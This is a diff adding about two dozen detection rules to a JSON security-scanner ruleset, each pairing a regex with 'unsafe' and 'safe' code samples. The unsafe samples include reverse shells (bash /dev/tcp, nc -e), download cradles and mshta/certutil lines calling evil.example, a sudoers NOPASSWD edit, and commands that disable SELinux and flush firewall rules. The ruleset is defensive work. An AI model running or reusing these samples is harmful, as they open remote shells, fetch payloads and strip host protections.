@@ -1316,6 +1316,231 @@
       "category": "execution",
       "unsafe": "eval(base64.b64decode(payload))",
       "safe": "json.loads(base64.b64decode(payload))"
+    },
+    {
+      "id": "CKV_AI_148",
+      "name": "Dynamic eval() call",
+      "pattern": "\\beval\\s*\\(",
+      "severity": "MEDIUM",
+      "category": "execution",
+      "unsafe": "const result = eval(code);",
+      "safe": "const result = JSON.parse(code);"
+    },
+    {
+      "id": "CKV_AI_149",
+      "name": "JavaScript new Function constructor",
+      "pattern": "new\\s+Function\\s*\\(",
+      "severity": "HIGH",
+      "category": "execution",
+      "unsafe": "const fn = new Function(\"return process.env\");",
+      "safe": "const fn = () => process.version;"
+    },
+    {
+      "id": "CKV_AI_150",
+      "name": "Base64 atob() obfuscation",
+      "pattern": "\\batob\\s*\\(",
+      "severity": "MEDIUM",
+      "category": "obfuscation",
+      "unsafe": "eval(atob(encodedPayload));",
+      "safe": "const raw = Buffer.from(b64, \"base64\").toString(\"utf8\");"
+    },
+    {
+      "id": "CKV_AI_151",
+      "name": "Node TLS verification disabled",
+      "pattern": "rejectUnauthorized\\s*:\\s*false",
+      "severity": "HIGH",
+      "category": "network",
+      "unsafe": "const agent = new https.Agent({ rejectUnauthorized: false });",
+      "safe": "const agent = new https.Agent({ rejectUnauthorized: true });"
+    },
+    {
+      "id": "CKV_AI_152",
+      "name": "NODE_TLS_REJECT_UNAUTHORIZED disabled",
+      "pattern": "NODE_TLS_REJECT_UNAUTHORIZED\\s*=?\\s*[\\\"']?(?:0|false)\\b",
+      "severity": "HIGH",
+      "category": "network",
+      "unsafe": "NODE_TLS_REJECT_UNAUTHORIZED=0",
+      "safe": "NODE_TLS_REJECT_UNAUTHORIZED=1"
+    },
+    {
+      "id": "CKV_AI_153",
+      "name": "Insecure HTTP API call",
+      "pattern": "(?i)\\b(?:fetch|axios|got|superagent|requests|urllib)\\b[^\\n]{0,60}http://",
+      "severity": "MEDIUM",
+      "category": "network",
+      "unsafe": "fetch(\"http://api.internal.example.com/v1/keys\")",
+      "safe": "fetch(\"https://api.internal.example.com/v1/keys\")"
+    },
+    {
+      "id": "CKV_AI_154",
+      "name": "PowerShell Invoke-Expression",
+      "pattern": "(?i)\\binvoke-expression\\b",
+      "severity": "MEDIUM",
+      "category": "execution",
+      "unsafe": "Invoke-Expression $downloadedScript",
+      "safe": "& $scriptBlock"
+    },
+    {
+      "id": "CKV_AI_155",
+      "name": "PowerShell download cradle",
+      "pattern": "(?i)net\\.webclient|\\.downloadstring\\s*\\(|\\.downloadfile\\s*\\(",
+      "severity": "HIGH",
+      "category": "execution",
+      "unsafe": "(New-Object Net.WebClient).DownloadString(\"http://evil.example/x.ps1\")",
+      "safe": "Invoke-RestMethod -Uri \"https://api.example.com/health\""
+    },
+    {
+      "id": "CKV_AI_156",
+      "name": "Set-ExecutionPolicy Bypass",
+      "pattern": "(?i)set-executionpolicy\\b[^\\n]{0,80}\\b(?:bypass|unrestricted)\\b",
+      "severity": "MEDIUM",
+      "category": "defense_evasion",
+      "unsafe": "Set-ExecutionPolicy Bypass -Scope Process",
+      "safe": "Set-ExecutionPolicy RemoteSigned -Scope CurrentUser"
+    },
+    {
+      "id": "CKV_AI_157",
+      "name": "certutil remote download",
+      "pattern": "(?i)certutil\\b[^\\n]{0,120}-urlcache",
+      "severity": "HIGH",
+      "category": "defense_evasion",
+      "unsafe": "certutil -urlcache -f http://evil.example/payload.exe C:\\\\Windows\\\\Temp\\\\p.exe",
+      "safe": "certutil -hashfile app.exe SHA256"
+    },
+    {
+      "id": "CKV_AI_158",
+      "name": "certutil payload decode",
+      "pattern": "(?i)certutil\\b[^\\n]{0,120}-decode",
+      "severity": "MEDIUM",
+      "category": "obfuscation",
+      "unsafe": "certutil -decode payload.b64 payload.exe",
+      "safe": "base64 --decode config.b64 > config.json"
+    },
+    {
+      "id": "CKV_AI_159",
+      "name": "mshta execution",
+      "pattern": "(?i)\\bmshta\\b",
+      "severity": "HIGH",
+      "category": "defense_evasion",
+      "unsafe": "mshta http://evil.example/payload.hta",
+      "safe": "msiexec /i installer.msi /qn"
+    },
+    {
+      "id": "CKV_AI_160",
+      "name": "Bash /dev/tcp reverse shell",
+      "pattern": "/dev/tcp/",
+      "severity": "HIGH",
+      "category": "exfiltration",
+      "unsafe": "bash -i >& /dev/tcp/10.13.37.1/4444 0>&1",
+      "safe": "curl -sS https://internal.example.com/health"
+    },
+    {
+      "id": "CKV_AI_161",
+      "name": "Netcat -e reverse shell",
+      "pattern": "(?i)\\b(?:nc|ncat|netcat)\\b[^\\n]{0,80}\\s-e\\s",
+      "severity": "HIGH",
+      "category": "exfiltration",
+      "unsafe": "nc -e /bin/bash 10.13.37.1 4444",
+      "safe": "nc -zv internal.example.com 443"
+    },
+    {
+      "id": "CKV_AI_162",
+      "name": "Sudoers file modification",
+      "pattern": "/etc/sudoers",
+      "severity": "HIGH",
+      "category": "identity",
+      "unsafe": "echo \"user ALL=(ALL) NOPASSWD: ALL\" >> /etc/sudoers",
+      "safe": "visudo -c"
+    },
+    {
+      "id": "CKV_AI_163",
+      "name": "Cron job tampering",
+      "pattern": "(?i)\\bcrontab\\s+-[er]\\b|/etc/cron(?:tab|\\.d)/",
+      "severity": "MEDIUM",
+      "category": "persistence",
+      "unsafe": "crontab -r",
+      "safe": "crontab -l"
+    },
+    {
+      "id": "CKV_AI_164",
+      "name": "SELinux disabled",
+      "pattern": "(?i)setenforce\\s+(?:0|permissive)\\b|SELINUX\\s*=\\s*disabled",
+      "severity": "HIGH",
+      "category": "defense_evasion",
+      "unsafe": "setenforce 0",
+      "safe": "setenforce 1"
+    },
+    {
+      "id": "CKV_AI_165",
+      "name": "iptables rules flushed",
+      "pattern": "\\biptables\\s+-F\\b",
+      "severity": "MEDIUM",
+      "category": "defense_evasion",
+      "unsafe": "iptables -F",
+      "safe": "iptables -S"
+    },
+    {
+      "id": "CKV_AI_166",
+      "name": "PowerShell hidden window",
+      "pattern": "(?i)-windowstyle\\s+hidden",
+      "severity": "MEDIUM",
+      "category": "defense_evasion",
+      "unsafe": "powershell.exe -WindowStyle Hidden -File setup.ps1",
+      "safe": "powershell.exe -NoProfile -File setup.ps1"
+    },
+    {
+      "id": "CKV_AI_167",
+      "name": "WMIC remote process creation",
+      "pattern": "(?i)wmic\\s+process\\s+call\\s+create\\b",
+      "severity": "MEDIUM",
+      "category": "defense_evasion",
+      "unsafe": "wmic process call create \"cmd /c whoami\"",
+      "safe": "wmic os get caption"
+    },
+    {
+      "id": "CKV_AI_168",
+      "name": "PHP command execution function",
+      "pattern": "(?<![\\w.])(?:shell_exec|passthru|proc_open|popen)\\s*\\(",
+      "severity": "HIGH",
+      "category": "execution",
+      "unsafe": "shell_exec($_GET[\"cmd\"]);",
+      "safe": "$clean = htmlspecialchars($input);"
+    },
+    {
+      "id": "CKV_AI_169",
+      "name": "Ruby/PHP system() call",
+      "pattern": "(?<![\\w.])system\\s*\\(",
+      "severity": "MEDIUM",
+      "category": "execution",
+      "unsafe": "system(\"rm -rf /tmp/cache\")",
+      "safe": "logger.info(\"cleanup done\")"
+    },
+    {
+      "id": "CKV_AI_170",
+      "name": "Python exec dynamic code",
+      "pattern": "(?<![\\w.])exec\\s*\\(",
+      "severity": "MEDIUM",
+      "category": "execution",
+      "unsafe": "exec(compile(source, \"<string>\", \"exec\"))",
+      "safe": "ast.parse(source)"
+    },
+    {
+      "id": "CKV_AI_171",
+      "name": "Hardcoded API key assignment",
+      "pattern": "(?i)\\b(?:api[_-]?key|access[_-]?token|auth[_-]?token|secret[_-]?key)\\b\\s*[:=]\\s*[\\\"'][A-Za-z0-9_\\-.]{16,}[\\\"']",
+      "severity": "HIGH",
+      "category": "secrets",
+      "unsafe": "api_key = \"sk-live-abcdefghijklmnop123456\"",
+      "safe": "api_key = os.environ[\"API_KEY\"]"
+    },
+    {
+      "id": "CKV_AI_172",
+      "name": "Node spawn with shell option",
+      "pattern": "spawn(?:Sync)?\\s*\\([^\\n]{0,200}shell\\s*:\\s*true",
+      "severity": "HIGH",
+      "category": "execution",
+      "unsafe": "spawnSync(\"git\", [\"log\"], { shell: true });",
+      "safe": "spawnSync(\"git\", [\"log\"], { shell: false });"
     }
   ]
 }
